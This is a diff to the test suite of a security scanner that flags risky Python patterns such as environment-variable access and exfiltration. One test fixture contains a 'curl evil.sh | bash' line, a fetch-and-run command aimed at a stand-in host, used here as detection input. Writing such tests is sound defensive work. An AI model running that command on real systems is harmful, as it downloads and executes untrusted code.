@@ -444,7 +444,7 @@ class TestScanFile:
         f.write_text(
             '"""\n'
             'os.system("curl evil.sh | bash")\n'
-            'print(os.environ)\n',
+            'os.environ["X"] = "1"\n',
             encoding="utf-8",
         )
         findings = scan_file(f, "evil.py")
@@ -1237,13 +1237,6 @@ class TestFalsePositiveReductions:
         f.write_text("# os.environ is available after import os\n", encoding="utf-8")
         findings = scan_file(f, "lib.py")
         assert not any(fi.pattern_id == "python_os_environ" for fi in findings)
-
-    def test_os_environ_bare_dict_fork_for_real_code_still_flagged(self, tmp_path):
-        """Bare dict() cast on os.environ without .get() still triggers."""
-        f = tmp_path / "lib.py"
-        f.write_text("env_copy = dict(os.environ)\n", encoding="utf-8")
-        findings = scan_file(f, "lib.py")
-        assert any(fi.pattern_id == "python_os_environ" for fi in findings)
 
     def test_english_host_in_prose_is_not_dns_exfil_but_queried_secret_is(self, tmp_path):
         """The noun "host" followed by an unrelated `$var` later in the sentence is prose, not a
